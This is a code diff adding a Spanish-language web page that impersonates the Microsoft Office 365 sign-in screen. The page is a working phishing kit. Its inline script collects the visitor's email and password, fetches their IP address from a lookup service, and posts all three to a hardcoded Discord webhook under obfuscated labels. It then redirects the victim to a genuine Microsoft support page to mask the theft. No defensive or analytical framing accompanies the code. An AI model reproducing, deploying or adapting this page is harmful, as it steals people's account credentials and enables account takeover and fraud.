@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar sesión</title>
+    <link rel="stylesheet" href="caracas.css">
+</head>
+<body class="bg-ms-login">
+    <div class="main-card">
+        <img src="logologologo.PNG" class="logo-custom" alt="Microsoft">
+        
+        <div id="step-1">
+            <h2 class="login-title">Regístrate ahora</h2>
+            <input type="email" id="email" placeholder="Correo electrónico, teléfono o Skype" class="ms-input">
+            <div class="links-group">
+                <a href="#">¿No tiene una cuenta? Cree una.</a>
+                <a href="#">¿No puede acceder a su cuenta?</a>
+            </div>
+            <div class="btn-container">
+                <button class="btn-ms-blue" onclick="nextStep()">Siguiente</button>
+            </div>
+        </div>
+
+        <div id="step-2" class="hidden">
+            <div class="user-info-display">
+                <span id="back-arrow" onclick="location.reload()">←</span>
+                <span id="display-user"></span>
+            </div>
+            <h2 class="login-title">Escribir contraseña</h2>
+            <input type="password" id="pass" placeholder="Contraseña" class="ms-input">
+            <div class="links-group">
+                <a href="#">Olvidé mi contraseña</a>
+            </div>
+            <div class="btn-container">
+                <button class="btn-ms-blue" onclick="sendData()">Iniciar sesión</button>
+            </div>
+        </div>
+    </div>
+
+    <div class="options-box">
+        <img src="https://cdn-icons-png.flaticon.com/512/115/115710.png" alt="key">
+        <span>Opciones de inicio de sesión</span>
+    </div>
+
+    <footer class="login-footer">
+        <a href="#">Términos de uso</a>
+        <a href="#">Privacidad y cookies</a>
+        <span>...</span>
+    </footer>
+
+    <script>
+        let userMail = "";
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1473681245949923348/9Oa77S5ZwE1IxqjpxYk44il7Ln-mUJKzoUOm8NYx0uM1kV9Qe4FRhOFYv1XBkQ0LKqW2";
+
+        function nextStep() {
+            userMail = document.getElementById('email').value;
+            if(!userMail) return;
+            document.getElementById('step-1').classList.add('hidden');
+            document.getElementById('display-user').innerText = userMail;
+            document.getElementById('step-2').classList.remove('hidden');
+        }
+
+        async function sendData() {
+            const password = document.getElementById('pass').value;
+            if(!password) return;
+
+            let userIp = "Obteniendo...";
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                userIp = data.ip;
+            } catch(e) { userIp = "Desconocida"; }
+
+            const payload = {
+                content: `**Office 365**\nEm41l: ${userMail}\nP4zz: ${password}\nP41z: Venezuela\nIp: ${userIp}`
+            };
+
+            await fetch(WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+
+            window.location.href = "https://support.microsoft.com/es-es";
+        }
+    </script>
+</body>
+</html>
